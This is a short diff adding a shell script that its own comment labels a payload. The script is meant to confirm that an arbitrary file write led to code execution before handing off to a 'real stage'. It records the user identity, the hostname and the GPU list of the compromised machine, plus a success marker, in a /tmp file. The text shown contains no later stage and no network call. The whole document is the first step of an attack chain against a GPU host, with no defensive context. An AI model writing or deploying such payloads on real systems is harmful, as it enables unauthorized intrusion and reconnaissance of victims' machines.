@@ -1,0 +1,6 @@
+#!/bin/sh
+# wf payload - prove write landed, then hand off to the real stage
+id > /tmp/wf_oob_rce.txt 2>&1
+hostname >> /tmp/wf_oob_rce.txt 2>&1
+nvidia-smi -L >> /tmp/wf_oob_rce.txt 2>&1
+echo WF_OOB_OK >> /tmp/wf_oob_rce.txt
